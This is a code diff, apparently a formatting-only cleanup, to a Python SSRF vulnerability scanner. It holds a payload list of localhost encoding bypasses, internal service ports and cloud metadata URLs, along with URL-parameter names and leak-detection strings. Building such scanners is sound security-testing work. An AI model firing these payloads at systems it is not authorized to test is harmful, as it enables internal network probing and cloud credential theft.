@@ -31,19 +31,19 @@ SSRF_PAYLOADS = [
     ("http://0.0.0.0/", None),
     ("http://[::1]/", None),
     # Localhost encoding bypasses
-    ("http://0x7f000001/", None),           # hex IP = 127.0.0.1
-    ("http://2130706433/", None),           # decimal IP = 127.0.0.1
-    ("http://017700000001/", None),         # octal IP = 127.0.0.1
-    ("http://127.0.0.1%3a80/", None),       # URL-encoded colon
-    ("http://127%2e0%2e0%2e1/", None),      # URL-encoded dots
+    ("http://0x7f000001/", None),  # hex IP = 127.0.0.1
+    ("http://2130706433/", None),  # decimal IP = 127.0.0.1
+    ("http://017700000001/", None),  # octal IP = 127.0.0.1
+    ("http://127.0.0.1%3a80/", None),  # URL-encoded colon
+    ("http://127%2e0%2e0%2e1/", None),  # URL-encoded dots
     # Common internal service ports
     ("http://127.0.0.1:22/", "SSH"),
-    ("http://127.0.0.1:3306/", None),       # MySQL
-    ("http://127.0.0.1:5432/", None),       # PostgreSQL
-    ("http://127.0.0.1:6379/", None),       # Redis
-    ("http://127.0.0.1:27017/", None),      # MongoDB
-    ("http://127.0.0.1:8080/", None),       # Alt HTTP
-    ("http://127.0.0.1:8500/", None),       # Consul
+    ("http://127.0.0.1:3306/", None),  # MySQL
+    ("http://127.0.0.1:5432/", None),  # PostgreSQL
+    ("http://127.0.0.1:6379/", None),  # Redis
+    ("http://127.0.0.1:27017/", None),  # MongoDB
+    ("http://127.0.0.1:8080/", None),  # Alt HTTP
+    ("http://127.0.0.1:8500/", None),  # Consul
     ("http://127.0.0.1:9200/", "cluster_name"),  # Elasticsearch
     # Cloud metadata — AWS
     ("http://169.254.169.254/latest/meta-data/", "ami-id"),
@@ -73,16 +73,58 @@ SSRF_PAYLOADS = [
 
 # Parameters likely to accept URLs
 URL_PARAM_NAMES = {
-    "url", "uri", "path", "dest", "redirect", "target",
-    "rurl", "return_url", "callback", "next", "data",
-    "reference", "site", "html", "val", "validate",
-    "domain", "feed", "host", "port", "to", "out",
-    "view", "dir", "show", "navigation", "open",
-    "file", "document", "folder", "pg", "style",
-    "doc", "img", "source", "page", "src",
-    "endpoint", "service", "proxy", "fetch", "load",
-    "import", "export", "webhook", "notify", "ping",
-    "resource", "location", "link", "ref", "goto",
+    "url",
+    "uri",
+    "path",
+    "dest",
+    "redirect",
+    "target",
+    "rurl",
+    "return_url",
+    "callback",
+    "next",
+    "data",
+    "reference",
+    "site",
+    "html",
+    "val",
+    "validate",
+    "domain",
+    "feed",
+    "host",
+    "port",
+    "to",
+    "out",
+    "view",
+    "dir",
+    "show",
+    "navigation",
+    "open",
+    "file",
+    "document",
+    "folder",
+    "pg",
+    "style",
+    "doc",
+    "img",
+    "source",
+    "page",
+    "src",
+    "endpoint",
+    "service",
+    "proxy",
+    "fetch",
+    "load",
+    "import",
+    "export",
+    "webhook",
+    "notify",
+    "ping",
+    "resource",
+    "location",
+    "link",
+    "ref",
+    "goto",
 }
 
 
@@ -116,17 +158,15 @@ class SSRFScanner(BaseScanner):
 
         for payload, marker in SSRF_PAYLOADS:
             # Skip cloud metadata in safe/moderate mode
-            if "169.254.169.254" in payload and not self._mode_allows("ssrf_cloud_metadata"):
+            if "169.254.169.254" in payload and not self._mode_allows(
+                "ssrf_cloud_metadata"
+            ):
                 continue
 
             if method == "GET":
-                resp = await self._request(
-                    client, "GET", url, params={param: payload}
-                )
+                resp = await self._request(client, "GET", url, params={param: payload})
             else:
-                resp = await self._request(
-                    client, "POST", url, data={param: payload}
-                )
+                resp = await self._request(client, "POST", url, data={param: payload})
 
             if resp is None:
                 continue
@@ -172,9 +212,16 @@ class SSRFScanner(BaseScanner):
                 # Content analysis: check if response contains internal
                 # service fingerprints (strong SSRF indicator)
                 content_indicators = [
-                    "localhost", "127.0.0.1", "internal",
-                    "metadata", "ami-id", "instance-id",
-                    "root:", "HOME=", "DB_", "REDIS",
+                    "localhost",
+                    "127.0.0.1",
+                    "internal",
+                    "metadata",
+                    "ami-id",
+                    "instance-id",
+                    "root:",
+                    "HOME=",
+                    "DB_",
+                    "REDIS",
                 ]
                 content_match = any(
                     ind.lower() in resp.text.lower()
@@ -186,57 +233,66 @@ class SSRFScanner(BaseScanner):
                     f"Marker '{marker}' found"
                     if marker and marker in resp.text
                     else f"Significant response diff: "
-                         f"{len(resp.text)} vs baseline {baseline_len}"
+                    f"{len(resp.text)} vs baseline {baseline_len}"
                 )
                 if secondary_confirmed:
                     evidence += f" [secondary: {secondary_marker}]"
                 if content_match:
                     evidence += " [internal content detected]"
 
-                self._add_finding(Vulnerability(
-                    name=(
-                        f"SSRF via {method} parameter '{param}'"
-                        + (" (Cloud Metadata)" if is_cloud_meta else "")
-                    ),
-                    category="SSRF",
-                    severity=severity,
-                    url=url,
-                    method=method,
-                    parameter=param,
-                    payload=payload,
-                    evidence=evidence,
-                    description=(
-                        f"The parameter '{param}' is vulnerable to SSRF. "
-                        f"The server fetched content from the injected URL "
-                        f"'{payload}'. "
-                        + (f"Secondary probe confirmed with '{secondary_marker}'. "
-                           if secondary_confirmed else "")
-                        + (f"Internal content patterns detected in response. "
-                           if content_match else "")
-                        + (
-                            " Cloud metadata endpoint was accessible, which "
-                            "can lead to credential theft."
-                            if is_cloud_meta else ""
-                        )
-                    ),
-                    impact=(
-                        "An attacker can make the server issue requests to "
-                        "internal services, cloud metadata endpoints, or "
-                        "arbitrary external hosts. This can leak credentials, "
-                        "scan internal networks, or access restricted services."
-                    ),
-                    recommendation=(
-                        "1. Validate and allowlist destination URLs.\n"
-                        "2. Block requests to private/internal IP ranges.\n"
-                        "3. Block access to cloud metadata endpoints "
-                        "(169.254.169.254).\n"
-                        "4. Use a dedicated HTTP client that does not follow "
-                        "redirects to internal IPs.\n"
-                        "5. Apply network-level controls (egress filtering)."
-                    ),
-                    confidence="high",
-                    raw_response_snippet=self._snippet(resp.text, 300),
-                ))
+                self._add_finding(
+                    Vulnerability(
+                        name=(
+                            f"SSRF via {method} parameter '{param}'"
+                            + (" (Cloud Metadata)" if is_cloud_meta else "")
+                        ),
+                        category="SSRF",
+                        severity=severity,
+                        url=url,
+                        method=method,
+                        parameter=param,
+                        payload=payload,
+                        evidence=evidence,
+                        description=(
+                            f"The parameter '{param}' is vulnerable to SSRF. "
+                            f"The server fetched content from the injected URL "
+                            f"'{payload}'. "
+                            + (
+                                f"Secondary probe confirmed with '{secondary_marker}'. "
+                                if secondary_confirmed
+                                else ""
+                            )
+                            + (
+                                "Internal content patterns detected in response. "
+                                if content_match
+                                else ""
+                            )
+                            + (
+                                " Cloud metadata endpoint was accessible, which "
+                                "can lead to credential theft."
+                                if is_cloud_meta
+                                else ""
+                            )
+                        ),
+                        impact=(
+                            "An attacker can make the server issue requests to "
+                            "internal services, cloud metadata endpoints, or "
+                            "arbitrary external hosts. This can leak credentials, "
+                            "scan internal networks, or access restricted services."
+                        ),
+                        recommendation=(
+                            "1. Validate and allowlist destination URLs.\n"
+                            "2. Block requests to private/internal IP ranges.\n"
+                            "3. Block access to cloud metadata endpoints "
+                            "(169.254.169.254).\n"
+                            "4. Use a dedicated HTTP client that does not follow "
+                            "redirects to internal IPs.\n"
+                            "5. Apply network-level controls (egress filtering)."
+                        ),
+                        confidence="high",
+                        raw_response_snippet=self._snippet(resp.text, 300),
+                    )
+                )
                 return  # One finding per param
 
     async def scan(self) -> list[Vulnerability]:
@@ -269,9 +325,7 @@ class SSRFScanner(BaseScanner):
                     if key in tested:
                         continue
                     tested.add(key)
-                    await self._test_param(
-                        client, form.action, field.name, form.method
-                    )
+                    await self._test_param(client, form.action, field.name, form.method)
 
         logger.info(
             f"[{self.name}] Complete — {len(self.findings)} findings, "
